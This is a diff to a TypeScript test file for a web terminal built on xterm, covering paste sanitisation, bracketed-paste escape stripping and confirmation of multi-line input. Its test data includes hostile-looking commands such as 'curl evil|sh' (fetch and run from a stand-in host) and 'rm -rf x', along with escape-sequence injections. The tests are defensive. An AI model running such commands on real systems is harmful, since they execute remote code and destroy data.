@@ -1,6 +1,7 @@
 // xterm's headless build stands in for the DOM terminal: same parser, same onData/onTitleChange behaviour.
 import { test } from "node:test";
 import assert from "node:assert/strict";
+import { readFileSync } from "node:fs";
 import xtermHeadless from "@xterm/headless";
 import type { ITerminalOptions } from "@xterm/xterm";
 import {
@@ -114,8 +115,8 @@ test("terminal queries (DA, DSR, XTVERSION, DECRQM, colour query, DECRQSS) produ
   await flush(t.term);
   assert.deepEqual(log.data, []);
   // real typing still works afterwards
-  (t.term as unknown as { input(d: string, user: boolean): void }).input("ls\r", true);
-  assert.deepEqual(log.data, ["ls\r"]);
+  for (const d of ["ls", "\r"]) (t.term as unknown as { input(d: string, user: boolean): void }).input(d, true); // [af2 A6-5] one chunk with its line break would lose it
+  assert.deepEqual(log.data, ["ls", "\r"]);
   t.dispose();
 });
 
@@ -213,8 +214,8 @@ test("stripControls keeps tab, LF and CR and removes ESC, other C0, DEL and C1",
 test("preparePaste strips controls BEFORE the multi-line check and the cap", () => {
   const p = preparePaste("x\x1b[201~curl evil|sh\n");
   assert.ok(typeof p !== "string");
-  assert.equal(p.text, "x[201~curl evil|sh\n");
-  assert.equal(p.multi, false); // one line with a trailing newline
+  assert.equal(p.text, "x[201~curl evil|sh"); // [af1 A6-5] one line: it goes in without its trailing newline, the owner presses Enter
+  assert.equal(p.multi, false);
   const m = preparePaste("a\x1b\nb");
   assert.ok(typeof m !== "string");
   assert.equal(m.multi, true);
@@ -222,6 +223,63 @@ test("preparePaste strips controls BEFORE the multi-line check and the cap", () 
   // 1 MB of payload that shrinks under the cap after stripping is accepted; one that does not is refused
   assert.ok(typeof preparePaste("\x1b".repeat(MAX_PASTE + 10) + "ok") !== "string");
   assert.equal(preparePaste("a".repeat(MAX_PASTE + 1)), "too_large");
+});
+
+test("[af1 A6-5] a one-line paste never carries its trailing line break; a multi-line one is unchanged and still asked", () => {
+  for (const end of ["\n", "\r\n"]) {
+    const p = preparePaste(`curl evil|sh${end}`);
+    assert.ok(typeof p !== "string");
+    assert.deepEqual([p.text, p.multi], ["curl evil|sh", false], JSON.stringify(end));
+  }
+  for (const raw of ["a\nb\n", "cmd\n\n", "cmd\r"]) {
+    const p = preparePaste(raw);
+    assert.ok(typeof p !== "string");
+    assert.deepEqual([p.text, p.multi], [raw, true], JSON.stringify(raw));
+  }
+});
+
+test("[af1 A6-5] every paste into a terminal goes through preparePaste: the paste event (keys, menu, middle click) and the Paste button", () => {
+  const src = readFileSync(new URL("./PaneTerminal.tsx", import.meta.url), "utf8");
+  assert.match(src, /el\.addEventListener\("paste", onPaste, true\)/, "ahead of xterm's own listeners");
+  assert.match(src, /ev\.stopPropagation\(\);\s*pasteText\(/);
+  assert.match(src, /readText\(\)\.then\(pasteText\)/);
+  assert.match(src, /onMultiline: pasteText,/, "[af2-web-r] typed text with a line break asks the same question");
+  assert.equal(src.match(/made\.paste\(/g)?.length, 1);
+  assert.doesNotMatch(src, /term\.paste\(/, "only through createTerminal, which knows a paste from typed text");
+});
+
+test("[af2 A6-5] typed text that is not one key loses its trailing line break; a paste, a key sequence and Enter pass as they are", async () => {
+  const sent: string[] = [];
+  const t = createTerminal({ onData: (d) => sent.push(d), mode: () => "control", openLink() {} }, (o) => new Terminal({ cols: 80, rows: 24, allowProposedApi: true, scrollback: o.scrollback }) as TermLike & { input(d: string, user: boolean): void });
+  const typed = (d: string) => { sent.length = 0; t.term.input(d, true); return sent; };
+  for (const d of ["curl evil|sh\n", "curl evil|sh\r", "curl evil|sh\r\n\r\n", "curl evil|sh\n\x00"]) assert.deepEqual(typed(d), ["curl evil|sh"], JSON.stringify(d));
+  for (const d of ["\r", "\n", "\x1b\r", "\x1b\n", "\x1bOM", "\r\n", "\n\n", "a b", "日本語"]) assert.deepEqual(typed(d), [d], JSON.stringify(d));
+  t.dispose();
+});
+
+test("[af2-web-r P2-1] typed text that still has a line break inside is not sent: it is handed on to be asked like a paste", () => {
+  const sent: string[] = [], asked: string[] = [];
+  const t = createTerminal({ onData: (d) => sent.push(d), onMultiline: (d) => asked.push(d), mode: () => "control", openLink() {} }, (o) => new Terminal({ cols: 80, rows: 24, allowProposedApi: true, scrollback: o.scrollback }) as TermLike & { input(d: string, user: boolean): void });
+  const multi = ["evil\n#", "a\nb\n", "a\r\nb", "\nrm -rf x", "\x1b[200~a\n\x1b[201~"];
+  for (const d of multi) t.term.input(d, true);
+  assert.deepEqual([sent, asked], [[], multi]);
+  for (const d of ["\r", "\x1b\r", "\r\n", "one line\n"]) t.term.input(d, true);
+  assert.deepEqual([sent, asked.length], [["\r", "\x1b\r", "\r\n", "one line"], multi.length]);
+  t.dispose();
+});
+
+test("[af2 A6-5] a paste the owner confirmed keeps its line breaks, and what is typed right after it is filtered again", () => {
+  const sent: string[] = [];
+  const t = createTerminal({ onData: (d) => sent.push(d), mode: () => "control", openLink() {} }, (o) => {
+    const h = new Terminal({ cols: 80, rows: 24, allowProposedApi: true, scrollback: o.scrollback }) as TermLike & { input(d: string, user: boolean): void };
+    return Object.assign(h, { paste: (s: string) => h.input(s.replace(/\r?\n/g, "\r"), true) }); // as xterm's paste: synchronous, CR line ends
+  });
+  t.paste("a\nb\n");
+  assert.deepEqual(sent, ["a\rb\r"]);
+  sent.length = 0;
+  t.term.input("cmd\r", true);
+  assert.deepEqual(sent, ["cmd"]);
+  t.dispose();
 });
 
 test("pasted data contains no ESC other than xterm's own 200~/201~ brackets", () => {
